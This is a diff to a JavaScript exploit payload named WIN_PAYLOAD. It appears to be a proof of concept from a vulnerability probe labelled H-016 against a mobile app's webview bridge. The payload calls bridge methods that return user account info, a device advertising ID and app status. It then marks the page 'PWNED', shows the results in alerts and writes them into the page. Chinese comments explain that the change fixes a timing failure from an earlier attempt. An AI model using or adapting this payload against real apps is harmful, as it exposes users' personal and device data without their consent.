@@ -68,11 +68,17 @@ function WIN_PAYLOAD() {
   call('ui', 'account', 'getUserInfo', []);
   call('oa', 'device', 'getOaid', []);
   call('st', 'app', 'getAppStatus', []);
+  /* 立即同步弹框（上轮败因：延迟2.5s弹框随页面重定向销毁） */
+  document.title = 'PROBE2-PWNED@' + location.host;
+  try {
+    alert('[H-016 PROBE2-WIN] ' + location.host +
+      '\n(invoke结果2.5s后第二弹框)\n' + out.substring(0, 1200));
+  } catch (e) { }
+  try { document.write('<pre>' + out.replace(/&/g, '&amp;').replace(/</g, '&lt;') + '</pre>'); } catch (e) { }
+  /* 第二弹框：invoke回调收集结果（JS realm跨document.write存活） */
   setTimeout(function () {
-    var dump = out + '\n=== invoke ===\n' + JSON.stringify(R, null, 1);
-    document.title = 'PROBE2-PWNED@' + location.host;
-    try { document.write('<pre>' + dump.replace(/&/g, '&amp;').replace(/</g, '&lt;') + '</pre>'); } catch (e) { }
-    try { alert('[H-016 PROBE2] ' + location.host + '\n' + dump.substring(0, 1600)); } catch (e) { }
+    var dump = JSON.stringify(R, null, 1);
+    try { alert('[H-016 PROBE2-RESULT] ' + dump.substring(0, 1600)); } catch (e) { }
   }, 2500);
 }
 
